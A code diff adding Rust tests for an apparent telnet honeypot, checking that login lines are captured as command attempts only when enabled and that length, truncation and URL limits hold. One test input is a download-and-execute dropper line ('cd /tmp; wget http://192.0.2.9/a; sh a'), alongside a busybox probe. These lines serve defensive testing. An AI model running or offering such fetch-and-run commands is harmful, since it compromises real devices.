@@ -664,3 +664,107 @@ async fn command_lines_become_command_attempts_only_when_turned_on() {
         }
     }
 }
+
+/// Send each `(username, password)` pair to a fresh decoy session and return its events.
+async fn login_lines(config: TelnetConfig, lines: &[&[u8]]) -> Vec<Event> {
+    let h = start(config, PasswordPolicy::Plain).await;
+    let mut s = TcpStream::connect(h.addr).await.unwrap();
+    let mut seen = Vec::new();
+    for user in lines {
+        read_until(&mut s, &mut seen, b"login: ").await;
+        seen.clear();
+        s.write_all(user).await.unwrap();
+        s.write_all(b"\r\n").await.unwrap();
+        read_until(&mut s, &mut seen, b"Password: ").await;
+        s.write_all(b"pw\r\n").await.unwrap();
+        read_until(&mut s, &mut seen, b"Login incorrect").await;
+    }
+    drop(s);
+    h.stop().await
+}
+
+fn command_attempts(events: &[Event]) -> Vec<&chimera_event::CommandAttempt> {
+    events
+        .iter()
+        .filter_map(|e| match &e.body {
+            EventBody::CommandAttempt(c) => Some(c),
+            _ => None,
+        })
+        .collect()
+}
+
+/// #103: with the shipped defaults no `command.attempt` is produced, whatever the input.
+#[tokio::test]
+async fn default_configuration_emits_no_command_attempts() {
+    assert!(!TelnetConfig::default().command_events);
+    let events = login_lines(
+        fast_config(),
+        &[
+            b"enable",
+            b"cd /tmp; wget http://192.0.2.9/a; sh a",
+            b"/bin/busybox X",
+        ],
+    )
+    .await;
+    assert!(command_attempts(&events).is_empty());
+    assert_eq!(auth_attempts(&events).len(), 3);
+}
+
+/// #103: boundary input sent over the wire comes out inside every limit and validates against the schema.
+#[tokio::test]
+async fn command_attempt_limits_hold_end_to_end() {
+    let config = TelnetConfig {
+        command_events: true,
+        max_attempts: 4,
+        max_line_bytes: 4096,
+        ..fast_config()
+    };
+    let nine_urls = format!(
+        "wget {}",
+        (0..9)
+            .map(|i| format!("http://u:p@192.0.2.{i}/a?k=v#f"))
+            .collect::<Vec<_>>()
+            .join(" ")
+    );
+    // 1024 bytes exactly, then 1025, then a multibyte character across the boundary.
+    let exact = format!("echo {}", "a".repeat(1024 - 5));
+    let over = format!("echo {}", "a".repeat(1025 - 5));
+    let multibyte = format!("echo {}{}", "a".repeat(1022 - 5), "€€");
+    let events = login_lines(
+        config,
+        &[
+            exact.as_bytes(),
+            over.as_bytes(),
+            multibyte.as_bytes(),
+            nine_urls.as_bytes(),
+        ],
+    )
+    .await;
+    let commands = command_attempts(&events);
+    assert_eq!(commands.len(), 4);
+
+    assert_eq!(commands[0].line, exact);
+    assert!(!commands[0].truncated);
+
+    assert_eq!(commands[1].line, exact, "the first 1024 bytes");
+    assert!(commands[1].truncated);
+
+    assert_eq!(commands[2].line.len(), 1022, "cut before the character");
+    assert!(commands[2].truncated);
+
+    assert_eq!(commands[3].urls.as_ref().map(Vec::len), Some(8));
+    assert!(commands[3].urls_truncated);
+    assert!(!commands[3].line.contains(['@', '?', '#']) && !commands[3].line.contains("k=v"));
+
+    for (i, c) in commands.iter().enumerate() {
+        assert_eq!(usize::try_from(c.command.get()).unwrap(), i + 1);
+        assert!(c.line.len() <= chimera_event::MAX_COMMAND_LINE_BYTES);
+        c.check().unwrap();
+        let json = serde_json::to_string(c).unwrap();
+        assert!(!json.contains("false"), "{json}");
+    }
+    Validator::new().check_all(&events);
+    for e in &events {
+        Event::from_json(&serde_json::to_string(e).unwrap()).unwrap();
+    }
+}
